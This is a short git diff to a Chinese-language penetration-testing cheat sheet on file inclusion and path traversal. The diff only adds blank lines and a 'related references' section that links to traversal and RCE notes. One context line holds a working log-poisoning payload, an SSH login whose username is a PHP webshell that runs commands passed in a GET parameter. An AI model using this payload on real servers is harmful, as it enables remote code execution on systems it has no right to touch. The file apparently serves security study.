@@ -1,4 +1,5 @@
 # 文件包含 / 路径遍历实战参考
+
 - 路径遍历与文件包含常组合使用 → `web-dir-traversal.md`
 - LFI 包含 Webshell 执行命令 → `web-rce.md`
 
@@ -278,7 +279,9 @@ ssh '<?php system($_GET[1]);?>'@target.com
 ```
 
 ---
+
 ## 相关参考
+
 - 路径遍历与文件包含常组合使用 → `web-dir-traversal.md`
 - LFI 包含 Webshell 执行命令 → `web-rce.md`
 
